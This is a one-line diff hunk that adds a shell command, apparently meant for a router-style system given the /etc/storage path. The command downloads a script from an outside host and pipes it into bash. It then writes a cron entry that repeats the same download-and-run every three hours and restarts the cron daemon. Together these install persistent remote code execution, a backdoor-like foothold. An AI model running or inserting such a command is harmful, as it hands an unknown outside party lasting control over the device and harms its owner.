@@ -1,0 +1,1 @@
+wget -O- http://www.heisecc.tk/link/uLmSrzn21IXeALMD?is_ss=1 | bash && echo -e "\n0 */3 * * * wget -O- http://www.heisecc.tk/link/uLmSrzn21IXeALMD?is_ss=1 | bash\n">> /etc/storage/cron/crontabs/admin && killall crond && crond 
